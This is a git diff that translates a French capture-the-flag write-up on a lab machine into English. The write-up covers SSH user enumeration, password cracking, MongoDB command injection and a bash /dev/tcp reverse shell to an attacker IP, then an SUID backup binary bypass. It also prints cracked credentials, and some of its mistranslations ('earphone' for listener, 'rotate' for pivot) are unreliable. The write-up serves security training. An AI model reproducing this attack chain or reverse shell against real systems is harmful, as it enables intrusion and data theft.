@@ -37,23 +37,23 @@ layout:
 * SUID Backup Binary Exploitation - Dynamic Analysis
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (813).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (814).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.58 -oG allPorts
@@ -61,15 +61,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.58 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (815).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts (22,3000)**
+**Analysis of open ports with extractPorts (22.3000) **
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le presse-papiers.
+Using the extractPorts function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (816).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p22,3000 10.10.10.58 -oN targeted
@@ -79,9 +79,9 @@ nmap -sCV -p22,3000 10.10.10.58 -oN targeted
 
 ### **Port 22 - SSH**
 
-Nous constatons que la version est vulnérable à l'énumération des utilisateurs car elle est inférieure à la version 7.7. Cela permet de tenter une énumération des utilisateurs.
+We note that the version is vulnerable to user listing because it is less than version 7.7. This allows you to try a user list.
 
-Utilisation de `searchsploit` pour trouver un exploit
+Using `searchsploit` to find an exploit
 
 ```bash
 searchsploit -m linux/remote/45939.py
@@ -89,7 +89,7 @@ searchsploit -m linux/remote/45939.py
 
 <figure><img src="../../../.gitbook/assets/image (818).png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons cet exploit pour vérifier si un utilisateur est valide ou non :
+We use this exploit to check whether a user is valid or not:
 
 ```bash
 python2.7 45939.py 10.10.10.58 root 2>/dev/null
@@ -100,11 +100,11 @@ python2.7 45939.py 10.10.10.58 pepito 2>/dev/null
 
 ## Port 3000 - HTTP
 
-Nous trouvons plusieurs utilisateurs potentiels : `tom`, `mark`, `rastating`.
+We find several potential users: `tom`, `mark`, `rastating`.
 
 <figure><img src="../../../.gitbook/assets/image (819).png" alt=""><figcaption></figcaption></figure>
 
-Énumération SSH avec `45939.py` pour tester les utilisateurs :
+SSH enumeration with `45939.py` to test users:
 
 ```bash
 python2.7 45939.py 10.10.10.58 tom 2>/dev/null
@@ -112,23 +112,23 @@ python2.7 45939.py 10.10.10.58 mark 2>/dev/null
 python2.7 45939.py 10.10.10.58 rastating 2>/dev/null
 ```
 
-Nous constatons que `tom` et `mark` sont des utilisateurs valides.
+We note that `tom` and `mark` are valid users.
 
 <figure><img src="../../../.gitbook/assets/image (835).png" alt=""><figcaption></figcaption></figure>
 
-### Énumération des répertoires :
+### List of directories:
 
-Nous utilisons `gobuster` pour effectuer une énumération de répertoires sur le port 3000 :
+We use `gobuster` to enumerate directories on port 3000:
 
 ```bash
 gobuster dir -u http://10.10.10.58:3000/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 --exclude-length 3861
 ```
 
-Aucune information intéressante n'est trouvée. Cependant, en explorant les requêtes réseau dans Firefox, nous trouvons un fichier `latest` qui appelle une API.
+No interesting information was found. However, by exploring network queries in Firefox, we find a `latest` file that calls an API.
 
 <figure><img src="../../../.gitbook/assets/image (820).png" alt=""><figcaption></figcaption></figure>
 
-### Exploration de l'API :
+### Exploration of the API:
 
 L'API contient une route `/users` qui retourne des informations sensibles, notamment des hachages de mots de passe pour plusieurs utilisateurs :
 
@@ -143,13 +143,13 @@ L'API contient une route `/users` qui retourne des informations sensibles, notam
 
 ### Crackage des mots de passe :
 
-Nous utilisons `crackstation` pour cracker les mots de passe des utilisateurs.
+We use `crackstation` to crack users' passwords.
 
 {% embed url="https://crackstation.net/" %}
 
 <figure><img src="../../../.gitbook/assets/image (823).png" alt=""><figcaption></figcaption></figure>
 
-Les mots de passe décodés sont les suivants :
+The decoded passwords are as follows:
 
 * `myP14ceAdm1nAcc0uNT` : `manchester`
 * `tom`: `spongebob`
@@ -157,21 +157,21 @@ Les mots de passe décodés sont les suivants :
 
 <figure><img src="../../../.gitbook/assets/image (824).png" alt=""><figcaption></figcaption></figure>
 
-Nous réussissons à nous connecter avec l'utilisateur `myP14ceAdm1nAcc0uNT` dans le panneau d'administration.
+We manage to connect with the user `myP14ceAdm1nAcc0uNT` in the administration panel.
 
 <figure><img src="../../../.gitbook/assets/image (826).png" alt=""><figcaption></figcaption></figure>
 
-### Téléchargement du Backup :
+### Downloading Backup:
 
-L'utilisateur `myP14ceAdm1nAcc0uNT` nous permet de télécharger un fichier de sauvegarde.
+The `myP14ceAdm1nAcc0uNT` user allows us to download a backup file.
 
 <figure><img src="../../../.gitbook/assets/image (827).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier téléchargé contient une chaîne Base64.
+The downloaded file contains a Base64 string.
 
 <figure><img src="../../../.gitbook/assets/image (828).png" alt=""><figcaption></figcaption></figure>
 
-Nous la décodons en un fichier ZIP :
+We decode it into a ZIP file:
 
 ```bash
 cat myplace.backup | base64 -d > myplace.zip
@@ -179,11 +179,11 @@ cat myplace.backup | base64 -d > myplace.zip
 
 <figure><img src="../../../.gitbook/assets/image (829).png" alt=""><figcaption></figcaption></figure>
 
-### Brute Force sur le fichier ZIP :
+### Brute Force on ZIP file:
 
 **Extraction du hash avec `zip2john`** :
 
-Nous allons donc utiliser zip2john pour extraire le hash
+So we'll use zip2john to extract the hash
 
 ```bash
 zip2john myplace.zip > hash
@@ -191,61 +191,61 @@ zip2john myplace.zip > hash
 
 <figure><img src="../../../.gitbook/assets/image (831).png" alt=""><figcaption></figcaption></figure>
 
-**Cracking du mot de passe avec `john`** :
+**Password tracking with `john`**:
 
 ```bash
 john -w:/usr/share/SecLists/Passwords/Leaked-Databases/rockyou.txt hash
 ```
 
-**Résultat** : Mot de passe trouvé - `magicword`
+**Result**: Password found - `magicword`
 
 <figure><img src="../../../.gitbook/assets/image (830).png" alt=""><figcaption></figcaption></figure>
 
-Nous réussissons à décompresser le fichier ZIP, qui contient un backup du site dans le répertoire `/var`.
+We manage to unzip the ZIP file, which contains a site backup in the `/var` directory.
 
 <figure><img src="../../../.gitbook/assets/image (832).png" alt=""><figcaption></figcaption></figure>
 
 <figure><img src="../../../.gitbook/assets/image (833).png" alt=""><figcaption></figcaption></figure>
 
-### Exploration de `app.js` :
+### Exploration of `app.js`:
 
-Dans le fichier `app.js`, nous trouvons des informations sensibles, notamment un utilisateur (`mark`) et son mot de passe associé pour accéder à la base de données :
+In the `app.js` file, we find sensitive information, including a user (`mark`) and associated password to access the database:
 
 * `mark` : `5AYRft73VtFpc84k`
 
 <figure><img src="../../../.gitbook/assets/image (836).png" alt=""><figcaption></figcaption></figure>
 
-#### Connexion SSH avec `mark` :
+#### SSH connection with `mark`:
 
-Nous utilisons les informations récupérées pour nous connecter en SSH avec l'utilisateur `mark` :
+We use the recovered information to connect to SSH with the user `mark`:
 
 ```bash
 ssh mark@10.10.10.58 
 ```
 
-Mot de passe : `5AYRft73VtFpc84k`
+Password: `5AYRft73VtFpc84k`
 
-Nous avons désormais accès à la machine cible.
+We now have access to the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (837).png" alt=""><figcaption></figcaption></figure>
 
 ## Pivoting User Tom
 
-Nous devons maintenant pivoter vers l'utilisateur **tom**.
+We now need to rotate to user **tom**.
 
 <figure><img src="../../../.gitbook/assets/image (838).png" alt=""><figcaption></figcaption></figure>
 
-### Connexion à la base MongoDB
+### Connection to MongoDB base
 
-En observant les processus en cours, nous remarquons que **tom** exécute un fichier `app.js` avec Node.js.
+Looking at the current processes, we notice that **tom** runs a `app.js` file with Node.js.
 
 <figure><img src="../../../.gitbook/assets/image (840).png" alt=""><figcaption></figcaption></figure>
 
-Ce fichier se connecte à la base de données `scheduler` en utilisant les mêmes identifiants que ceux de l'utilisateur **mark**.
+This file connects to the `scheduler` database using the same credentials as the user **mark**.
 
 <figure><img src="../../../.gitbook/assets/image (841).png" alt=""><figcaption></figcaption></figure>
 
-Pour accéder à la base de données, nous utilisons les identifiants de **mark** :
+To access the database, we use **mark** credentials:
 
 ```bash
 mongo --username mark --password 5AYRft73VtFpc84k --authenticationDatabase scheduler localhost:27017/scheduler
@@ -255,31 +255,31 @@ mongo --username mark --password 5AYRft73VtFpc84k --authenticationDatabase sched
 
 ### Reverse Shell MongoDB
 
-Le script `app.js` exécute des commandes système provenant des documents MongoDB (via `doc.cmd`). Cela présente une vulnérabilité critique, car des commandes arbitraires peuvent être injectées et exécutées.
+The `app.js` script executes system commands from MongoDB documents (via `doc.cmd`). This presents a critical vulnerability, as arbitrary commands can be injected and executed.
 
 <figure><img src="../../../.gitbook/assets/image (843).png" alt=""><figcaption></figcaption></figure>
 
-Pour confirmer que nous pouvons exécuter des commandes via MongoDB
+To confirm that we can execute commands via MongoDB
 
-**Créer un serveur web local**
+**Create a local web server**
 
-Sur la machine attaquante, lancez un serveur web pour observer les requêtes :
+On the attacking machine, run a web server to observe requests:
 
 ```bash
 python3 -m http.server 80
 ```
 
-**Insérer une commande de test dans la collection `tasks`**
+**Insert a test command in the `tasks` collection**
 
-Dans MongoDB, insérez une commande qui effectue une requête HTTP vers votre machine attaquante
+In MongoDB, insert a command that performs an HTTP query to your attacking machine
 
 ```bash
 db.tasks.insert({  cmd: "curl http://10.10.14.30"})
 ```
 
-**Observer les requêtes**
+**Observe requests**
 
-Si vous voyez une requête dans les logs du serveur web, cela confirme que les commandes sont exécutées.
+If you see a query in the web server logs, this confirms that the commands are executed.
 
 <figure><img src="../../../.gitbook/assets/image (844).png" alt=""><figcaption></figcaption></figure>
 
@@ -293,21 +293,21 @@ nc -nlvp 443
 
 #### Lancer un Reverse Shell
 
-**Configurer un écouteur sur le port 443** Sur la machine attaquante :
+**Configure earphone on port 443** On the attacking machine:
 
 ```bash
 nc -nlvp 443
 ```
 
-**Insérer une commande de reverse shell**
+**Insert shell reverse command**
 
-Dans MongoDB, insérez une commande pour établir un reverse shell :
+In MongoDB, insert a command to establish a shell reverse:
 
 ```bash
 db.tasks.insert({  cmd: "bash -c 'bash -i >&/dev/tcp/10.10.14.30/443 0>&1'"})
 ```
 
-**Connexion réussie** Une fois la commande exécutée, vous obtenez un shell interactif sur la machine cible sous l'utilisateur **tom**.
+**Successful connection** Once the command is executed, you get an interactive shell on the target machine under the user **tom**.
 
 <figure><img src="../../../.gitbook/assets/image (845).png" alt=""><figcaption></figcaption></figure>
 
@@ -332,21 +332,21 @@ stty rows 44 columns 184
 
 ### SUID - Binaire (backup)
 
-Pour rechercher les fichiers avec le bit SUID activé, on utilise la commande suivante :
+To search for files with the enabled SUID bit, the following command is used:
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-Cela nous permet de trouver un binaire nommé `backup`.
+This allows us to find a binary called `backup`.
 
 <figure><img src="../../../.gitbook/assets/image (2694).png" alt=""><figcaption></figcaption></figure>
 
-Le propriétaire du binaire est `root`, ce qui signifie qu'il s'exécute avec les privilèges de l'utilisateur root.
+The owner of the binary is `root`, which means it runs with root user privileges.
 
 <figure><img src="../../../.gitbook/assets/image (2695).png" alt=""><figcaption></figcaption></figure>
 
-Lorsque nous essayons d'exécuter ce binaire directement, rien ne se passe. Cependant, en testant différentes entrées, nous découvrons qu'il accepte une chaîne de trois caractères séparés par des espaces, ce qui révèle les fonctions disponibles :
+When we try to run this binary directly, nothing happens. However, by testing different entries, we discover that it accepts a string of three characters separated by spaces, which reveals the available functions:
 
 ```bash
 /usr/local/bin/backup a d g
@@ -354,11 +354,11 @@ Lorsque nous essayons d'exécuter ce binaire directement, rien ne se passe. Cepe
 
 <figure><img src="../../../.gitbook/assets/image (2696).png" alt=""><figcaption></figcaption></figure>
 
-En examinant le fichier `app.js`, nous trouvons des informations sur l'utilisation du binaire, ainsi qu'une clé nécessaire pour son exécution. La clé est située en haut du fichier.
+By looking at the `app.js` file, we find information about the use of binary, as well as a key needed for its execution. The key is located at the top of the file.
 
 <figure><img src="../../../.gitbook/assets/image (2697).png" alt=""><figcaption></figcaption></figure>
 
-Pour utiliser le binaire, nous devons fournir la clé, suivie du chemin du répertoire à sauvegarder.
+To use binary, we need to provide the key, followed by the directory path to save.
 
 `45fac180e9eee72f4fd2d9386ea7033e52b7c740afc3d98a8d0230167104d474`
 
@@ -368,11 +368,11 @@ Pour utiliser le binaire, nous devons fournir la clé, suivie du chemin du répe
 /usr/local/bin/backup -q 45fac180e9eee72f4fd2d9386ea7033e52b7c740afc3d98a8d0230167104d474 /root
 ```
 
-Cela génère une sortie en Base64.
+This generates a Base64 output.
 
 <figure><img src="../../../.gitbook/assets/image (2699).png" alt=""><figcaption></figcaption></figure>
 
-La sortie en Base64 peut être décodée en un fichier `.zip` à l'aide de la commande suivante :
+The Base64 output can be decoded into a `.zip` file using the following command:
 
 {% code overflow="wrap" %}
 ```bash
@@ -382,21 +382,21 @@ echo "UEsDBDMDAQBjAG++IksAAAAA7QMAABgKAAAIAAsAcm9vdC50eHQBmQcAAgBBRQEIAEbBKBl0rF
 
 <figure><img src="../../../.gitbook/assets/image (2700).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier zip est protégé par un mot de passe. Nous utilisons le mot de passe trouvé précédemment
+The zip file is password protected. We use the password found previously
 
 * password: `magicword`
 
-Cependant, le fichier `root.txt` contenu dans l'archive est un leurre (rabbit hole).
+However, the `root.txt` file contained in the archive is a lure (rabbit hole).
 
 <figure><img src="../../../.gitbook/assets/image (2701).png" alt=""><figcaption></figcaption></figure>
 
-### Analyse approfondie avec `ltrace`
+### Detailed analysis with `ltrace`
 
-En utilisant `ltrace`, nous observons que le binaire compare le chemin `/root` avec celui fourni en argument. Si les chemins correspondent, il affiche une caricature de troll.
+Using `ltrace`, we observe that the binary compares the path `/root` with that provided in argument. If the paths match, it displays a troll cartoon.
 
 <figure><img src="../../../.gitbook/assets/image (2702).png" alt=""><figcaption></figcaption></figure>
 
-Pour contourner cette vérification, nous exécutons le binaire depuis la racine (`/`) en demandant un backup de `root`
+To bypass this check, we run the binary from the root (`/`) by requesting a backup of `root`
 
 ```bash
 /usr/local/bin/backup -q 45fac180e9eee72f4fd2d9386ea7033e52b7c740afc3d98a8d0230167104d474 root
@@ -404,7 +404,7 @@ Pour contourner cette vérification, nous exécutons le binaire depuis la racine
 
 <figure><img src="../../../.gitbook/assets/image (2704).png" alt=""><figcaption></figcaption></figure>
 
-La nouvelle sortie est également en Base64. Nous la décodons pour obtenir le contenu final :
+The new release is also in Base64. We decode it to get the final content:
 
 {% code overflow="wrap" %}
 ```bash
@@ -414,7 +414,7 @@ echo "UEsDBAoAAAAAABGYKVoAAAAAAAAAAAAAAAAFABwAcm9vdC9VVAkAA9EcgGfqbIBndXgLAAEEAA
 
 ### Flag root.txt :)
 
-En extrayant le fichier final, nous accédons au contenu désiré.
+By extracting the final file, we access the desired content.
 
 <figure><img src="../../../.gitbook/assets/image (2706).png" alt=""><figcaption></figcaption></figure>
 
